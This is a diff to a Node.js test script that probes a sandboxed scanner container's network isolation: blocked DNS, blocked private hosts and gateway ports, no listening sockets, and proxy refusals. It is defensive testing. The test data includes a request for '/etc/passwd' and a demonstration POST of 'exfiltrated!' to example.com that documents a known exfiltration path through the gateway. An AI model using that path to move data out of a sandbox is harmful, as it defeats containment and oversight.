@@ -6,6 +6,8 @@
 import net from "node:net";
 import dns from "node:dns/promises";
 import http from "node:http";
+import os from "node:os";
+import { readFileSync } from "node:fs";
 
 const results = [];
 const note = (name, expect, got) => {
@@ -57,7 +59,18 @@ note("DNS: example.com does not resolve from the scanner", "failed", await dns.l
 note("DNS: the app's name does not resolve", "failed", await dns.lookup("app").then(() => "resolved", () => "failed"));
 note("DNS: host.docker.internal does not resolve", "failed", await dns.lookup("host.docker.internal").then(() => "resolved", () => "failed"));
 const gateway = process.argv[2]; // the app container's address on its own network, given by the caller
+const victim = process.argv[3]; // a disposable server on the gateway's OUTBOUND network (a stand-in for any private host)
 if (gateway) note(`direct to the app container (${gateway}:3000)`, "failed", await direct(gateway, 3000));
+if (victim) note(`direct to a private host on the gateway's outbound network (${victim}:80)`, "failed", await direct(victim, 80));
+// The scan network's own gateway address (Docker gives an internal network one, but nothing is behind it).
+const mine = Object.values(os.networkInterfaces()).flat().find((i) => i.family === "IPv4" && !i.internal)?.address;
+if (mine) {
+  const dot1 = mine.replace(/\.\d+$/, ".1");
+  for (const port of [22, 80, 443, 2375, 3000, 3199, 8080]) note(`direct to the scan network's gateway address (${dot1}:${port})`, "failed", await direct(dot1, port));
+}
+// Nothing in the scanner container may be reachable over TCP either: no listening TCP socket at all (the browser is driven over a pipe, the control channel is a Unix socket).
+const listening = ["/proc/net/tcp", "/proc/net/tcp6"].flatMap((f) => { try { return readFileSync(f, "utf8").split("\n").slice(1).filter((l) => l.trim().split(/\s+/)[3] === "0A"); } catch { return []; } });
+note("the scanner container has no TCP listening socket", 0, listening.length);
 // The only peer on the scanner's network is the gateway; its proxy port is expected, nothing else of it.
 note("the egress proxy port is reachable (positive control)", "connected", await direct("egress", 3128));
 note("the egress container's other ports are not", "failed", await direct("egress", 22));
@@ -96,8 +109,29 @@ for (const [name, url] of [
   ["GET http://example.com:22/ (port)", "http://example.com:22/"],
   ["GET http://user:pass@example.com/ (credentials)", "http://user:pass@example.com/"],
 ]) note(`proxy ${name} is refused`, 403, await viaForward(url));
+if (gateway) {
+  note("proxy CONNECT the app container's address :443 is refused (a private address)", 403, await viaConnect(`${gateway}:443`));
+  note("proxy GET the app container's address :80 is refused", 403, await viaForward(`http://${gateway}:80/`));
+}
+if (victim) {
+  note("proxy CONNECT a private host on the gateway's outbound network :80 is refused", 403, await viaConnect(`${victim}:80`));
+  note("proxy GET a private host on the gateway's outbound network is refused", 403, await viaForward(`http://${victim}:80/`));
+}
 note("proxy refuses a non-http scheme", 400, await viaForward("ftp://example.com/"));
 note("proxy refuses a relative request", 400, await viaForward("/etc/passwd"));
+
+// KNOWN RESIDUAL, shown not hidden: the gateway exists to let the browser reach public sites, so a compromised
+// scanner can also send data to ANY public web server on 80/443 through it. Nothing here can stop that.
+{
+  const status = await new Promise((resolve) => {
+    const req = http.request({ ...PROXY, method: "POST", path: "http://example.com/", headers: { host: "example.com", "content-length": 11 }, timeout: 8000 });
+    req.on("response", (res) => (res.resume(), resolve(res.statusCode)));
+    req.on("timeout", () => (req.destroy(), resolve("timeout")));
+    req.on("error", () => resolve("error"));
+    req.end("exfiltrated!");
+  });
+  console.log(JSON.stringify({ residual: true, name: "a compromised scanner can POST data to any public web server on 80/443 through the gateway (data leaves; not preventable by this design)", got: status }));
+}
 
 const bad = results.filter((r) => !r.ok).length;
 console.log(JSON.stringify({ summary: true, total: results.length, failed: bad }));
